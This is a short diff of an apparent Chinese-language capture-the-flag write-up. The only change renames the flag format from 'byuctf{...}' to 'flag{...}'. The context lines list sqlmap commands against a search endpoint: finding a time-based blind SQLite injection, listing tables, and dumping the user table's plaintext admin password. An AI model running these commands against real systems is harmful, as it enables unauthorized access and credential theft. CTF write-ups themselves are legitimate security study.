@@ -47,7 +47,7 @@ verification:
 1. `sqlmap -u "https://target/search?recipe_name=&description=&tags=Dessert"` 识别注入点（time-based blind, SQLite）。
 2. `--tables` 列出 7 张表，锁定 user 表。
 3. `-T user --columns` 从建表语句取得 password 字段。
-4. `-T user -C password --dump` 拖出明文 `byuctf{...}`（即 admin 密码）。
+4. `-T user -C password --dump` 拖出明文 `flag{...}`（即 admin 密码）。
 
 ## PoC
 
